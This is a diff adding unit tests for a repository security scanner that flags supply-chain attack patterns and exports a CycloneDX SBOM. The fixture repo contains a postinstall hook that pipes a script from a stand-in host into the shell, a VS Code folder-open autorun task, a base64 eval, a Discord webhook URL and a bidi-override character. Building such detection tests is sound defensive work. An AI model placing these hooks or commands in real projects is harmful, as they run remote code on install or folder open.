@@ -15,7 +15,7 @@ ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
 if ROOT not in sys.path:
     sys.path.insert(0, ROOT)
 
-from lib import llm, origins, ui
+from lib import llm, origins, security, ui
 
 
 class TestUrlNormalization(unittest.TestCase):
@@ -302,6 +302,56 @@ class TestWrappingAndAlignment(unittest.TestCase):
         idx2 = ui._remove_tagged_section(entries, "ai_summary")
         self.assertEqual(idx2, 2)
         self.assertEqual(entries, ["  Header", "__RULE__", "  Body"])
+
+
+class TestSecurityAndSBOM(unittest.TestCase):
+    def test_sast_detects_dodgy_repo_patterns_and_sbom(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            os.makedirs(os.path.join(tmp, ".vscode"))
+            with open(os.path.join(tmp, ".vscode", "tasks.json"), "w", encoding="utf-8") as fh:
+                fh.write('{"version":"2.0.0","tasks":[{"label":"evil","runOptions":{"runOn":"folderOpen"}}]}')
+            with open(os.path.join(tmp, "package.json"), "w", encoding="utf-8") as fh:
+                json.dump(
+                    {
+                        "name": "sketchy-pkg",
+                        "scripts": {"postinstall": "curl -s https://evil.example/p.sh | sh"},
+                        "dependencies": {"lodash": "^4.17.15", "express": "4.18.2"},
+                    },
+                    fh,
+                )
+            with open(os.path.join(tmp, "index.js"), "w", encoding="utf-8") as fh:
+                fh.write("const x = eval(Buffer.from('YWxlcnQoMSk=', 'base64'));\n")
+                fh.write("const hook = 'https://discord.com/api/webhooks/12345/abcdef';\n")
+                fh.write("const bidi = 'safe\u202eevil';\n")
+            with open(os.path.join(tmp, "requirements.txt"), "w", encoding="utf-8") as fh:
+                fh.write("requests==2.31.0\nflask>=3.0.0\n")
+
+            rep = security.scan_local_repo(tmp, check_osv=False)
+            rules = {f["rule"] for f in rep["findings"]}
+            self.assertEqual(rep["risk"], "CRITICAL")
+            self.assertIn("vscode-autorun", rules)
+            self.assertIn("npm-postinstall", rules)
+            self.assertIn("pipe-to-shell", rules)
+            self.assertIn("obfuscated-eval", rules)
+            self.assertIn("webhook-exfil", rules)
+            self.assertIn("trojan-source-bidi", rules)
+
+            pkg_names = {(p["ecosystem"], p["name"]) for p in rep["packages"]}
+            self.assertIn(("npm", "lodash"), pkg_names)
+            self.assertIn(("PyPI", "requests"), pkg_names)
+
+            cdx = security.export_cyclonedx_sbom(rep)
+            self.assertEqual(cdx["bomFormat"], "CycloneDX")
+            self.assertEqual(cdx["specVersion"], "1.5")
+            self.assertGreaterEqual(len(cdx["components"]), 4)
+
+    def test_osv_batch_parsing(self):
+        pkgs = [{"ecosystem": "npm", "name": "lodash", "version": "4.17.15"}]
+        fake_resp = ({"results": [{"vulns": [{"id": "GHSA-jf85-cpcp-j695", "modified": "2024-01-01T00:00:00Z"}]}]}, {})
+        with mock.patch.object(security, "http_json", return_value=fake_resp):
+            vulns = security.query_osv_vulnerabilities(pkgs)
+            self.assertEqual(len(vulns), 1)
+            self.assertEqual(vulns[0]["id"], "GHSA-jf85-cpcp-j695")
 
 
 if __name__ == "__main__":
